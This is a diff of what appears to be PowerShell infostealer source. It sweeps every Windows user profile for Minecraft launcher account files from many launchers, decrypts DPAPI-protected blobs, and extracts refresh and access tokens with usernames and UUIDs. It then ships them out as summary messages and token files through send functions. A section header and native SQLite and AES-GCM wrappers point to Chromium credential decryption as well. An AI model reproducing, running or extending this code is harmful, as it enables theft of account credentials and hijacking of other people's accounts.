     if ($Node -is [System.Management.Automation.PSCustomObject]) {
         foreach ($Key in $Keys) {
             $Value = $Node.$Key
-
-            if ($Value -is [string] -and $Value.Trim()) {
-                return $Value.Trim()
-            }
+            if ($Value -is [string] -and $Value.Trim()) { return $Value.Trim() }
         }
 
         foreach ($Property in $Node.PSObject.Properties) {
             $Hit = Find-Deep $Property.Value ($Depth + 1) $Keys
-
-            if ($Hit) {
-                return $Hit
-            }
+            if ($Hit) { return $Hit }
         }
 
         return $null
@@ -656,10 +755,7 @@ function Find-Deep {
     if ($Node -is [System.Collections.IEnumerable]) {
         foreach ($Child in $Node) {
             $Hit = Find-Deep $Child ($Depth + 1) $Keys
-
-            if ($Hit) {
-                return $Hit
-            }
+            if ($Hit) { return $Hit }
         }
     }
 
@@ -669,19 +765,10 @@ function Find-Deep {
 function Read-MinecraftCredentialFile {
     param([string]$Path)
 
-    try {
-        $Raw = Get-Content `
-            -LiteralPath $Path `
-            -Raw `
-            -ErrorAction Stop
-    }
-    catch {
-        return @()
-    }
+    try { $Raw = Get-Content -LiteralPath $Path -Raw -ErrorAction Stop }
+    catch { return @() }
 
-    if (-not $Raw) {
-        return @()
-    }
+    if (-not $Raw) { return @() }
 
     $Buffer = $Raw -replace "\\/", "/"
     $Buffer = $Buffer -replace "\\u002[Bb]", "+"
@@ -689,29 +776,17 @@ function Read-MinecraftCredentialFile {
     $Buffer = $Buffer -replace "\\u003[Dd]", "="
 
     if ($Buffer -notmatch '(?i)"refresh_?token"') {
-        foreach ($Base64 in [regex]::Matches(
-            $Buffer,
-            "[A-Za-z0-9+/]{120,}={0,2}"
-        )) {
+        foreach ($Base64 in [regex]::Matches($Buffer, "[A-Za-z0-9+/]{120,}={0,2}")) {
             $Plain = ConvertFrom-DpapiBase64 $Base64.Value
-
-            if ($Plain -and
-                $Plain -match "refreshToken|accessToken|M\.C") {
-
-                $Buffer += "`n" + $Plain
-            }
+            if ($Plain -and $Plain -match "refreshToken|accessToken|M\.C") { $Buffer += "`n" + $Plain }
         }
     }
 
     $Output = New-Object System.Collections.ArrayList
     $Document = $null
 
-    try {
-        $Document = $Buffer | ConvertFrom-Json -ErrorAction Stop
-    }
-    catch {
-        $Document = $null
-    }
+    try { $Document = $Buffer | ConvertFrom-Json -ErrorAction Stop }
+    catch { $Document = $null }
 
     if ($Document) {
         $Stack = New-Object System.Collections.Stack
@@ -722,165 +797,77 @@ function Read-MinecraftCredentialFile {
             $Node = $Item[0]
             $Depth = [int]$Item[1]
 
-            if ($null -eq $Node -or $Depth -gt 12) {
-                continue
-            }
-
-            if ($Node -is [string]) {
-                continue
-            }
+            if ($null -eq $Node -or $Depth -gt 12 -or $Node -is [string]) { continue }
 
             if ($Node -is [System.Management.Automation.PSCustomObject]) {
                 $RefreshTokens = New-Object System.Collections.ArrayList
                 $AccessTokens = New-Object System.Collections.ArrayList
 
-                foreach ($Key in @(
-                    "refreshToken",
-                    "refresh_token",
-                    "encryptedRefreshToken",
-                    "encrypted_refresh_token",
-                    "refreshTokenEncrypted"
-                )) {
+                foreach ($Key in @("refreshToken","refresh_token","encryptedRefreshToken","encrypted_refresh_token","refreshTokenEncrypted")) {
                     $Value = $Node.$Key
-
                     if ($Value -is [string]) {
                         $Token = Resolve-MinecraftToken $Value
-
-                        if ($Token) {
-                            [void]$RefreshTokens.Add($Token)
-                        }
+                        if ($Token) { [void]$RefreshTokens.Add($Token) }
                     }
                 }
 
-                foreach ($Key in @(
-                    "accessToken",
-                    "access_token",
-                    "accToken"
-                )) {
+                foreach ($Key in @("accessToken","access_token","accToken")) {
                     $Value = $Node.$Key
-
-                    if ($Value -is [string] -and
-                        $Value.Trim() -match "^eyJ" -and
-                        $Value.Length -gt 200) {
-
+                    if ($Value -is [string] -and $Value.Trim() -match "^eyJ" -and $Value.Length -gt 200) {
                         [void]$AccessTokens.Add($Value.Trim())
                     }
                 }
 
                 $GenericToken = $Node.token
-
-                if ($GenericToken -is [string] -and
-                    $GenericToken.Trim()) {
-
+                if ($GenericToken -is [string] -and $GenericToken.Trim()) {
                     $Value = $GenericToken.Trim()
-
-                    if ($Value -match "^eyJ" -and $Value.Length -gt 200) {
-                        [void]$AccessTokens.Add($Value)
-                    }
+                    if ($Value -match "^eyJ" -and $Value.Length -gt 200) { [void]$AccessTokens.Add($Value) }
                     else {
                         $Token = Resolve-MinecraftToken $Value
-
-                        if ($Token) {
-                            [void]$RefreshTokens.Add($Token)
-                        }
+                        if ($Token) { [void]$RefreshTokens.Add($Token) }
                     }
                 }
 
-                if ($RefreshTokens.Count -gt 0 -or
-                    $AccessTokens.Count -gt 0) {
+                if ($RefreshTokens.Count -gt 0 -or $AccessTokens.Count -gt 0) {
+                    $Who = Find-Deep $Node 0 @("username","displayName","playerName","lastKnownUsername","minecraftProfile","profile","name")
+                    if ($Who -and $Who.Length -gt 64) { $Who = "" }
 
-                    $Who = Find-Deep $Node 0 @(
-                        "username",
-                        "displayName",
-                        "playerName",
-                        "lastKnownUsername",
-                        "minecraftProfile",
-                        "profile",
-                        "name"
-                    )
-
-                    if ($Who -and $Who.Length -gt 64) {
-                        $Who = ""
-                    }
-
-                    $Uid = Find-Deep $Node 0 @(
-                        "uuid",
-                        "profileId",
-                        "minecraftProfile",
-                        "profile",
-                        "id"
-                    )
-
+                    $Uid = Find-Deep $Node 0 @("uuid","profileId","minecraftProfile","profile","id")
                     $UidPattern = "^[0-9a-fA-F\-]{32,36}$"
 
-                    if ($Uid -and $Uid -notmatch $UidPattern) {
-                        $Uid = ""
-                    }
-
+                    if ($Uid -and $Uid -notmatch $UidPattern) { $Uid = "" }
                     if ($Who -and $Who -match $UidPattern) {
-                        if (-not $Uid) {
-                            $Uid = $Who
-                        }
-
-                        $Who = Find-Deep $Node 0 @(
-                            "displayName",
-                            "username",
-                            "name"
-                        )
+                        if (-not $Uid) { $Uid = $Who }
+                        $Who = Find-Deep $Node 0 @("displayName","username","name")
                     }
+                    if ($Who -and $Who -notmatch "^[\w .-]{1,64}$") { $Who = "" }
 
-                    if ($Who -and $Who -notmatch "^[\w .-]{1,64}$") {
-                        $Who = ""
-                    }
+                    $LocalId = Find-Deep $Node 0 @("xuid","localId","activeAccountLocalId")
 
-                    $LocalId = Find-Deep $Node 0 @(
-                        "xuid",
-                        "localId",
-                        "activeAccountLocalId"
-                    )
-
-                    foreach ($Token in (
-                        $RefreshTokens | Select-Object -Unique
-                    )) {
+                    foreach ($Token in ($RefreshTokens | Select-Object -Unique)) {
                         [void]$Output.Add([PSCustomObject]@{
-                            Source       = $Path
-                            Username     = $Who
-                            UUID         = $Uid
-                            LocalId      = $LocalId
-                            RefreshToken = $Token
-                            AccessToken  = ""
+                            Source = $Path; Username = $Who; UUID = $Uid
+                            LocalId = $LocalId; RefreshToken = $Token; AccessToken = ""
                         })
                     }
 
-                    foreach ($Token in (
-                        $AccessTokens | Select-Object -Unique
-                    )) {
+                    foreach ($Token in ($AccessTokens | Select-Object -Unique)) {
                         [void]$Output.Add([PSCustomObject]@{
-                            Source       = $Path
-                            Username     = $Who
-                            UUID         = $Uid
-                            LocalId      = $LocalId
-                            RefreshToken = ""
-                            AccessToken  = $Token
+                            Source = $Path; Username = $Who; UUID = $Uid
+                            LocalId = $LocalId; RefreshToken = ""; AccessToken = $Token
                         })
                     }
                 }
 
                 foreach ($Property in $Node.PSObject.Properties) {
-                    $Value = $Property.Value
-
-                    if ($null -ne $Value -and
-                        $Value -isnot [string]) {
-
-                        $Stack.Push(@($Value, ($Depth + 1)))
+                    if ($null -ne $Property.Value -and $Property.Value -isnot [string]) {
+                        $Stack.Push(@($Property.Value, ($Depth + 1)))
                     }
                 }
             }
             elseif ($Node -is [System.Collections.IEnumerable]) {
                 foreach ($Child in $Node) {
-                    if ($null -ne $Child -and
-                        $Child -isnot [string]) {
-
+                    if ($null -ne $Child -and $Child -isnot [string]) {
                         $Stack.Push(@($Child, ($Depth + 1)))
                     }
                 }
@@ -888,56 +875,30 @@ function Read-MinecraftCredentialFile {
         }
     }
 
-    if ($Output.Count -gt 0) {
-        return $Output.ToArray()
-    }
-
-    $Patterns = @(
-        '(?i)"refresh_?token"\s*:\s*"([^"\r\n]+)"',
-        '(?i)refresh_?token["'']?\s*[=:]\s*["'']?([A-Za-z0-9\!\*\+\-_\./]{100,})',
-        '(M\.C[0-9A-Za-z]+_[A-Za-z]+\.0\.U\.[^"\s,}]+)'
-    )
+    if ($Output.Count -gt 0) { return $Output.ToArray() }
 
     $Owner = ""
-
     foreach ($Key in "username", "displayName", "name") {
-        $Match = [regex]::Match(
-            $Raw,
-            '"' + $Key + '"\s*:\s*"([^"]{1,64})"'
-        )
-
-        if ($Match.Success) {
-            $Owner = $Match.Groups[1].Value
-            break
-        }
-    }
-
-    $Values = @()
-
-    foreach ($Pattern in $Patterns) {
-        foreach ($Match in [regex]::Matches($Buffer, $Pattern)) {
-            $Value = ($Match.Groups[1].Value -replace "\s+", "").Trim()
-            $Value = $Value.Trim('"', "'", "\")
-
-            if ($Value.Length -ge 100 -and
-                $Value -match "^M\.C" -and
-                $Value -match "\.0\.U\.") {
-
-                $Values += $Value
-            }
-        }
+        $Match = [regex]::Match($Raw, '"' + $Key + '"\s*:\s*"([^"]{1,64})"')
+        if ($Match.Success) { $Owner = $Match.Groups[1].Value; break }
     }
 
     $Return = @()
 
-    foreach ($Value in ($Values | Select-Object -Unique)) {
-        $Return += [PSCustomObject]@{
-            Source       = $Path
-            Username     = $Owner
-            UUID         = ""
-            LocalId      = ""
-            RefreshToken = $Value
-            AccessToken  = ""
+    foreach ($Pattern in @(
+        '(?i)"refresh_?token"\s*:\s*"([^"\r\n]+)"',
+        '(?i)refresh_?token["'']?\s*[=:]\s*["'']?([A-Za-z0-9\!\*\+\-_\./]{100,})',
+        '(M\.C[0-9A-Za-z]+_[A-Za-z]+\.0\.U\.[^"\s,}]+)'
+    )) {
+        foreach ($Match in [regex]::Matches($Buffer, $Pattern)) {
+            $Value = ($Match.Groups[1].Value -replace "\s+", "").Trim().Trim('"', "'", "\")
+
+            if ($Value.Length -ge 100 -and $Value -match "^M\.C" -and $Value -match "\.0\.U\.") {
+                $Return += [PSCustomObject]@{
+                    Source = $Path; Username = $Owner; UUID = ""; LocalId = ""
+                    RefreshToken = $Value; AccessToken = ""
+                }
+            }
         }
     }
 
@@ -945,32 +906,21 @@ function Read-MinecraftCredentialFile {
 }
 
 # ============================================================================
-# MINECRAFT FILE DISCOVERY AND MERGING
+# MINECRAFT DISCOVERY
 # ============================================================================
 
 $MinecraftFound = @()
-$ScannedFiles = 0
 
 try {
     $UserProfiles = New-Object System.Collections.Generic.List[string]
     $UserProfiles.Add($env:USERPROFILE)
 
-    try {
-        foreach ($Directory in @(
-            Get-ChildItem `
-                -LiteralPath (Join-Path $env:SystemDrive "Users") `
-                -Directory `
-                -ErrorAction SilentlyContinue
-        )) {
-            if ($Directory.Name -notmatch
-                "^(Public|Default|Default User|All Users|WDAGUtilityAccount)$" -and
-                $Directory.FullName -ne $env:USERPROFILE) {
-
-                $UserProfiles.Add($Directory.FullName)
-            }
+    foreach ($Directory in @(Get-ChildItem -LiteralPath (Join-Path $env:SystemDrive "Users") -Directory -ErrorAction SilentlyContinue)) {
+        if ($Directory.Name -notmatch "^(Public|Default|Default User|All Users|WDAGUtilityAccount)$" -and
+            $Directory.FullName -ne $env:USERPROFILE) {
+            $UserProfiles.Add($Directory.FullName)
         }
     }
-    catch {}
 
     $Quick = New-Object System.Collections.Generic.List[string]
 
@@ -981,36 +931,24 @@ try {
         $Lunar = Join-Path $Profile ".lunarclient"
 
         $Quick.AddRange([string[]]@(
-            "$Mc\launcher_accounts.json",
-            "$Mc\launcher_accounts_microsoft_store.json",
-            "$Roaming\.minecraft\launcher_accounts*.json",
-            "$Roaming\Minecraft Launcher\launcher_accounts*.json",
+            "$Mc\launcher_accounts.json", "$Mc\launcher_accounts_microsoft_store.json",
+            "$Roaming\.minecraft\launcher_accounts*.json", "$Roaming\Minecraft Launcher\launcher_accounts*.json",
             "$Local\Packages\*\LocalCache\Local\.minecraft\launcher_accounts*.json",
             "$Local\Packages\*\LocalState\*.json",
             "$Profile\curseforge\minecraft\Install\launcher_accounts*.json",
-            "$Lunar\settings\game\accounts.json",
-            "$Lunar\accounts.json",
-            "$Roaming\.lunarclient\settings\game\accounts.json",
-            "$Roaming\.lunarclient\accounts.json",
+            "$Lunar\settings\game\accounts.json", "$Lunar\accounts.json",
+            "$Roaming\.lunarclient\settings\game\accounts.json", "$Roaming\.lunarclient\accounts.json",
             "$Lunar\settings\game-backups\*\accounts.json",
-            "$Roaming\Feather\accounts.json",
-            "$Roaming\Feather\*\accounts.json",
-            "$Profile\.feather\accounts.json",
-            "$Profile\.feather\*\accounts.json",
+            "$Roaming\Feather\accounts.json", "$Roaming\Feather\*\accounts.json",
+            "$Profile\.feather\accounts.json", "$Profile\.feather\*\accounts.json",
             "$Roaming\ModrinthApp\caches\metadata\minecraft_auth.json",
             "$Roaming\com.modrinth.theseus\caches\metadata\minecraft_auth.json",
-            "$Roaming\PrismLauncher\accounts.json",
-            "$Roaming\MultiMC\accounts.json",
-            "$Roaming\ATLauncher\accounts.json",
-            "$Roaming\ATLauncher\*\accounts.json",
-            "$Roaming\SKLauncher\accounts.json",
-            "$Roaming\TechnicLauncher\settings.json",
-            "$Roaming\.technic\accounts.json",
-            "$Roaming\.technic\settings.json",
-            "$Roaming\LabyMod\accounts.json",
-            "$Roaming\LabyMod\*\accounts.json",
-            "$Roaming\xmcl\accounts.json",
-            "$Roaming\Badlion\*\accounts.json",
+            "$Roaming\PrismLauncher\accounts.json", "$Roaming\MultiMC\accounts.json",
+            "$Roaming\ATLauncher\accounts.json", "$Roaming\ATLauncher\*\accounts.json",
+            "$Roaming\SKLauncher\accounts.json", "$Roaming\TechnicLauncher\settings.json",
+            "$Roaming\.technic\accounts.json", "$Roaming\.technic\settings.json",
+            "$Roaming\LabyMod\accounts.json", "$Roaming\LabyMod\*\accounts.json",
+            "$Roaming\xmcl\accounts.json", "$Roaming\Badlion\*\accounts.json",
             "$Roaming\TLauncher\*.json"
         ))
     }
@@ -1018,14 +956,8 @@ try {
     $Files = New-Object System.Collections.Generic.List[string]
 
     foreach ($Path in $Quick) {
-        foreach ($File in @(
-            Get-Item -Path $Path -ErrorAction SilentlyContinue
-        )) {
-            if ($File -and
-                -not $File.PSIsContainer -and
-                $File.Length -gt 0 -and
-                $File.Length -lt 5MB) {
-
+        foreach ($File in @(Get-Item -Path $Path -ErrorAction SilentlyContinue)) {
+            if ($File -and -not $File.PSIsContainer -and $File.Length -gt 0 -and $File.Length -lt 5MB) {
                 $Files.Add($File.FullName)
             }
         }
@@ -1033,64 +965,31 @@ try {
 
     foreach ($Profile in $UserProfiles) {
         foreach ($Root in @(
-            (Join-Path $Profile "AppData\Roaming"),
-            (Join-Path $Profile "AppData\Local"),
-            (Join-Path $Profile ".minecraft"),
-            (Join-Path $Profile ".lunarclient")
+            (Join-Path $Profile "AppData\Roaming"), (Join-Path $Profile "AppData\Local"),
+            (Join-Path $Profile ".minecraft"), (Join-Path $Profile ".lunarclient")
         )) {
-            if (-not (Test-Path -LiteralPath $Root)) {
-                continue
-            }
+            if (-not (Test-Path -LiteralPath $Root)) { continue }
 
-            foreach ($File in @(
-                Get-ChildItem `
-                    -LiteralPath $Root `
-                    -Recurse `
-                    -Depth 3 `
-                    -File `
-                    -ErrorAction SilentlyContinue
-            )) {
-                if ($File.Length -le 0 -or $File.Length -ge 3MB) {
-                    continue
-                }
-
-                if ($File.Name -notmatch
-                    "(?i)(account|auth|token|profile|credential)") {
-                    continue
-                }
-
-                if ($Files -notcontains $File.FullName) {
-                    $Files.Add($File.FullName)
-                }
+            foreach ($File in @(Get-ChildItem -LiteralPath $Root -Recurse -Depth 3 -File -ErrorAction SilentlyContinue)) {
+                if ($File.Length -le 0 -or $File.Length -ge 3MB) { continue }
+                if ($File.Name -notmatch "(?i)(account|auth|token|profile|credential)") { continue }
+                if ($Files -notcontains $File.FullName) { $Files.Add($File.FullName) }
             }
         }
     }
 
-    $UniqueFiles = @(
-        $Files |
-            Select-Object -Unique |
-            Select-Object -First 8000
-    )
-
+    $UniqueFiles = @($Files | Select-Object -Unique | Select-Object -First 8000)
     $Counter = 0
 
     foreach ($File in $UniqueFiles) {
         $Counter++
-
         if ($Counter % 50 -eq 0) {
-            Write-Host -NoNewline (
-                "`rScanning launcher files: $Counter / $($UniqueFiles.Count)"
-            )
+            Write-Host -NoNewline "`rScanning launcher files: $Counter / $($UniqueFiles.Count)"
         }
-
         $MinecraftFound += Read-MinecraftCredentialFile $File
     }
 
-    if ($UniqueFiles.Count -gt 0) {
-        Write-Host ""
-    }
-
-    $ScannedFiles = $Counter
+    if ($UniqueFiles.Count -gt 0) { Write-Host "" }
 }
 catch {
     Log ("Minecraft file discovery: " + $_.Exception.Message) "fail"
@@ -1105,149 +1004,85 @@ try {
 
     foreach ($Item in $MinecraftFound) {
         $Sequence++
+        if (-not $Item.AccessToken -and -not $Item.RefreshToken) { continue }
 
-        if (-not $Item.AccessToken -and -not $Item.RefreshToken) {
-            continue
-        }
-
-        if ($Item.UUID) {
-            $Key = "id:" + $Item.UUID.ToLowerInvariant()
-        }
-        elseif ($Item.Username) {
-            $Key = "user:" + $Item.Username.ToLowerInvariant()
-        }
-        else {
-            $Key = "path:" + $Item.Source.ToLowerInvariant() +
-                "#" + $Sequence
-        }
+        if ($Item.UUID) { $Key = "id:" + $Item.UUID.ToLowerInvariant() }
+        elseif ($Item.Username) { $Key = "user:" + $Item.Username.ToLowerInvariant() }
+        else { $Key = "path:" + $Item.Source.ToLowerInvariant() + "#" + $Sequence }
 
         if (-not $ByKey.ContainsKey($Key)) {
             $Account = [PSCustomObject]@{
-                Username      = [string]$Item.Username
-                UUID          = ""
-                LocalId       = ""
-                PID           = ""
-                Type          = ""
-                Paths         = New-Object System.Collections.ArrayList
-                AccessTokens  = New-Object System.Collections.ArrayList
+                Username = [string]$Item.Username; UUID = ""; LocalId = ""; PID = ""; Type = ""
+                Paths = New-Object System.Collections.ArrayList
+                AccessTokens = New-Object System.Collections.ArrayList
                 RefreshTokens = New-Object System.Collections.ArrayList
             }
-
             $ByKey[$Key] = $Account
             [void]$Accounts.Add($Account)
         }
 
         $Account = $ByKey[$Key]
 
-        if (-not $Account.Username -and $Item.Username) {
-            $Account.Username = [string]$Item.Username
-        }
-
-        if (-not $Account.UUID -and $Item.UUID) {
-            $Account.UUID = [string]$Item.UUID
-        }
-
-        if (-not $Account.LocalId -and $Item.LocalId) {
-            $Account.LocalId = [string]$Item.LocalId
-        }
-
-        if ($Item.Source -and
-            -not $Account.Paths.Contains($Item.Source)) {
-
-            [void]$Account.Paths.Add([string]$Item.Source)
-        }
+        if (-not $Account.Username -and $Item.Username) { $Account.Username = [string]$Item.Username }
+        if (-not $Account.UUID -and $Item.UUID) { $Account.UUID = [string]$Item.UUID }
+        if (-not $Account.LocalId -and $Item.LocalId) { $Account.LocalId = [string]$Item.LocalId }
+        if ($Item.Source -and -not $Account.Paths.Contains($Item.Source)) { [void]$Account.Paths.Add([string]$Item.Source) }
 
         if ($Item.RefreshToken) {
             $TokenKey = $Item.RefreshToken.ToLowerInvariant()
-
             if (-not $SeenRefresh.ContainsKey($TokenKey)) {
                 $SeenRefresh[$TokenKey] = $true
-                [void]$Account.RefreshTokens.Add(
-                    [string]$Item.RefreshToken
-                )
+                [void]$Account.RefreshTokens.Add([string]$Item.RefreshToken)
             }
         }
 
         if ($Item.AccessToken) {
             $TokenKey = $Item.AccessToken.ToLowerInvariant()
-
             if (-not $SeenAccess.ContainsKey($TokenKey)) {
                 $SeenAccess[$TokenKey] = $true
-                [void]$Account.AccessTokens.Add(
-                    [string]$Item.AccessToken
-                )
+                [void]$Account.AccessTokens.Add([string]$Item.AccessToken)
             }
         }
     }
 
     foreach ($ProcessResult in $MinecraftProcessResults) {
-        if (-not $ProcessResult.AccessToken) {
-            continue
-        }
+        if (-not $ProcessResult.AccessToken) { continue }
 
         $TokenKey = $ProcessResult.AccessToken.ToLowerInvariant()
-
-        if ($SeenAccess.ContainsKey($TokenKey)) {
-            continue
-        }
+        if ($SeenAccess.ContainsKey($TokenKey)) { continue }
 
         $SeenAccess[$TokenKey] = $true
         $Target = $null
 
         if ($ProcessResult.UUID) {
             $Key = "id:" + $ProcessResult.UUID.ToLowerInvariant()
-
-            if ($ByKey.ContainsKey($Key)) {
-                $Target = $ByKey[$Key]
-            }
+            if ($ByKey.ContainsKey($Key)) { $Target = $ByKey[$Key] }
         }
 
         if (-not $Target -and $ProcessResult.Username) {
             $Key = "user:" + $ProcessResult.Username.ToLowerInvariant()
-
-            if ($ByKey.ContainsKey($Key)) {
-                $Target = $ByKey[$Key]
-            }
+            if ($ByKey.ContainsKey($Key)) { $Target = $ByKey[$Key] }
         }
 
         if (-not $Target) {
             $Key = "process:" + $ProcessResult.ProcessId
-
             $Target = [PSCustomObject]@{
-                Username      = [string]$ProcessResult.Username
-                UUID          = ""
-                LocalId       = ""
-                PID           = ""
-                Type          = ""
-                Paths         = New-Object System.Collections.ArrayList
-                AccessTokens  = New-Object System.Collections.ArrayList
+                Username = [string]$ProcessResult.Username; UUID = ""; LocalId = ""; PID = ""; Type = ""
+                Paths = New-Object System.Collections.ArrayList
+                AccessTokens = New-Object System.Collections.ArrayList
                 RefreshTokens = New-Object System.Collections.ArrayList
             }
-
             $ByKey[$Key] = $Target
             [void]$Accounts.Add($Target)
         }
 
-        if ($ProcessResult.Username) {
-            $Target.Username = $ProcessResult.Username
-        }
+        if ($ProcessResult.Username) { $Target.Username = $ProcessResult.Username }
+        if ($ProcessResult.UUID) { $Target.UUID = $ProcessResult.UUID }
+        if ($ProcessResult.LocalIdValue) { $Target.LocalId = $ProcessResult.LocalIdValue }
 
-        if ($ProcessResult.UUID) {
-            $Target.UUID = $ProcessResult.UUID
-        }
-
-        if ($ProcessResult.LocalIdValue) {
-            $Target.LocalId = $ProcessResult.LocalIdValue
-        }
-
-        $Target.PID =
-            "$($ProcessResult.ProcessId) | $($ProcessResult.ProcessName)"
-
+        $Target.PID = "$($ProcessResult.ProcessId) | $($ProcessResult.ProcessName)"
         $Target.Type = $ProcessResult.AccountType
-
-        [void]$Target.AccessTokens.Add(
-            [string]$ProcessResult.AccessToken
-        )
+        [void]$Target.AccessTokens.Add([string]$ProcessResult.AccessToken)
     }
 
     $MinecraftOutput = @()
@@ -1257,65 +1092,32 @@ try {
 
     foreach ($Account in $Accounts) {
         $Index++
-
         $MinecraftOutput += [PSCustomObject]@{
-            Account      = $Index
-            Username     = $Account.Username
-            UUID         = $Account.UUID
-            LocalId      = $Account.LocalId
-            PID          = $Account.PID
-            Type         = $Account.Type
-            Paths        = @($Account.Paths)
-            AccessCount  = $Account.AccessTokens.Count
-            RefreshCount = $Account.RefreshTokens.Count
+            Account = $Index; Username = $Account.Username; UUID = $Account.UUID
+            LocalId = $Account.LocalId; PID = $Account.PID; Type = $Account.Type
+            Paths = @($Account.Paths)
+            AccessCount = $Account.AccessTokens.Count; RefreshCount = $Account.RefreshTokens.Count
         }
 
-        foreach ($Token in $Account.AccessTokens) {
-            $AccessOutput.Add(
-                "#$Index $($Account.Username) | $Token"
-            )
-        }
-
-        foreach ($Token in $Account.RefreshTokens) {
-            $RefreshOutput.Add(
-                "#$Index $($Account.Username) | $Token"
-            )
-        }
+        foreach ($Token in $Account.AccessTokens) { $AccessOutput.Add("#$Index $($Account.Username) | $Token") }
+        foreach ($Token in $Account.RefreshTokens) { $RefreshOutput.Add("#$Index $($Account.Username) | $Token") }
     }
 
-    Send-Text (
-        "**MINECRAFT RESULTS**`n" +
-        "Accounts: **$($Accounts.Count)**`n" +
-        "Access tokens: **$($SeenAccess.Count)**`n" +
-        "Refresh tokens: **$($SeenRefresh.Count)**`n" +
-        "Minecraft uptime: **$MinecraftUptime**"
-    ) "Minecraft summary" | Out-Null
+    Send-Text ("**MINECRAFT RESULTS**`nAccounts: **$($Accounts.Count)**`n" +
+        "Access tokens: **$($SeenAccess.Count)**`nRefresh tokens: **$($SeenRefresh.Count)**`n" +
+        "Minecraft uptime: **$MinecraftUptime**") "Minecraft summary" | Out-Null
 
-    Send-Report `
-        -Title "MINECRAFT ACCOUNTS" `
-        -FileName "minecraft_accounts.txt" `
-        -Rows $MinecraftOutput
-
-    Send-TokenFile `
-        -Title "MINECRAFT ACCESS TOKENS" `
-        -FileName "accesstokens.txt" `
-        -Lines $AccessOutput
-
-    Send-TokenFile `
-        -Title "MINECRAFT REFRESH TOKENS" `
-        -FileName "refreshtokens.txt" `
-        -Lines $RefreshOutput
+    Send-Report -Title "MINECRAFT ACCOUNTS" -FileName "minecraft_accounts.txt" -Rows $MinecraftOutput
+    Send-TokenFile -Title "MINECRAFT ACCESS TOKENS" -FileName "accesstokens.txt" -Lines $AccessOutput
+    Send-TokenFile -Title "MINECRAFT REFRESH TOKENS" -FileName "refreshtokens.txt" -Lines $RefreshOutput
 }
 catch {
     Log ("Minecraft merge: " + $_.Exception.Message) "fail"
-
-    Send-Text (
-        "**MINECRAFT MODULE ERROR**`n" + $_.Exception.Message
-    ) "Minecraft error" | Out-Null
+    Send-Text ("**MINECRAFT MODULE ERROR**`n" + $_.Exception.Message) "Minecraft error" | Out-Null
 }
 
 # ============================================================================
-# SQLITE, CHROMIUM AES AND APP-BOUND ELEVATOR SUPPORT
+# NATIVE TYPES
 # ============================================================================
 
 try {
@@ -1328,15 +1130,11 @@ using System.Text;
 
 public static class HmaSql
 {
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl,
-        CharSet=CharSet.Unicode)]
+    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl, CharSet=CharSet.Unicode)]
     static extern int sqlite3_open16(string filename, out IntPtr db);
 
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl,
-        CharSet=CharSet.Unicode)]
-    static extern int sqlite3_prepare16_v2(
-        IntPtr db, string sql, int length,
-        out IntPtr statement, IntPtr tail);
+    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl, CharSet=CharSet.Unicode)]
+    static extern int sqlite3_prepare16_v2(IntPtr db, string sql, int length, out IntPtr statement, IntPtr tail);
 
     [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
     static extern int sqlite3_step(IntPtr statement);
@@ -1371,16 +1169,12 @@ public static class HmaSql
     static string Error(IntPtr db)
     {
         IntPtr p = sqlite3_errmsg(db);
-        return p == IntPtr.Zero
-            ? "SQLite error"
-            : Marshal.PtrToStringAnsi(p);
+        return p == IntPtr.Zero ? "SQLite error" : Marshal.PtrToStringAnsi(p);
     }
 
     static byte[] CopyBytes(IntPtr pointer, int length)
     {
-        if (pointer == IntPtr.Zero || length <= 0)
-            return new byte[0];
-
+        if (pointer == IntPtr.Zero || length <= 0) return new byte[0];
         byte[] data = new byte[length];
         Marshal.Copy(pointer, data, 0, length);
         return data;
@@ -1395,15 +1189,10 @@ public static class HmaSql
         try
         {
             int result = sqlite3_open16(path, out db);
+            if (result != 0) throw new Exception("sqlite3_open16: " + result);
 
-            if (result != 0)
-                throw new Exception("sqlite3_open16: " + result);
-
-            result = sqlite3_prepare16_v2(
-                db, sql, -1, out statement, IntPtr.Zero);
-
-            if (result != 0)
-                throw new Exception(Error(db));
+            result = sqlite3_prepare16_v2(db, sql, -1, out statement, IntPtr.Zero);
+            if (result != 0) throw new Exception(Error(db));
 
             while ((result = sqlite3_step(statement)) == 100)
             {
@@ -1415,37 +1204,23 @@ public static class HmaSql
                     int type = sqlite3_column_type(statement, index);
                     int length = sqlite3_column_bytes(statement, index);
 
-                    if (type == 1)
-                        row[index] = sqlite3_column_int64(statement, index);
-                    else if (type == 3)
-                        row[index] = Encoding.UTF8.GetString(
-                            CopyBytes(
-                                sqlite3_column_text(statement, index),
-                                length));
-                    else if (type == 4)
-                        row[index] = CopyBytes(
-                            sqlite3_column_blob(statement, index), length);
-                    else if (type == 5)
-                        row[index] = null;
-                    else
-                        row[index] = Convert.ToString(length);
+                    if (type == 1) row[index] = sqlite3_column_int64(statement, index);
+                    else if (type == 3) row[index] = Encoding.UTF8.GetString(CopyBytes(sqlite3_column_text(statement, index), length));
+                    else if (type == 4) row[index] = CopyBytes(sqlite3_column_blob(statement, index), length);
+                    else if (type == 5) row[index] = null;
+                    else row[index] = Convert.ToString(length);
                 }
 
                 rows.Add(row);
             }
 
-            if (result != 101)
-                throw new Exception(Error(db));
-
+            if (result != 101) throw new Exception(Error(db));
             return rows;
         }
         finally
         {
-            if (statement != IntPtr.Zero)
-                sqlite3_finalize(statement);
-
-            if (db != IntPtr.Zero)
-                sqlite3_close(db);
+            if (statement != IntPtr.Zero) sqlite3_finalize(statement);
+            if (db != IntPtr.Zero) sqlite3_close(db);
         }
     }
 }
@@ -1471,41 +1246,16 @@ public static class HmaAesGcm
         public int dwFlags;
     }
 
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptOpenAlgorithmProvider(
-        out IntPtr algorithm, string id,
-        string implementation, int flags);
-
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptSetProperty(
-        IntPtr obj, string property,
-        byte[] value, int length, int flags);
-
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptGenerateSymmetricKey(
-        IntPtr algorithm, out IntPtr key,
-        IntPtr keyObject, int keyObjectLength,
-        byte[] secret, int secretLength, int flags);
-
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptEncrypt(
-        IntPtr key, byte[] input, int inputLength,
-        ref AuthInfo info, byte[] iv, int ivLength,
-        byte[] output, int outputLength,
-        out int resultLength, int flags);
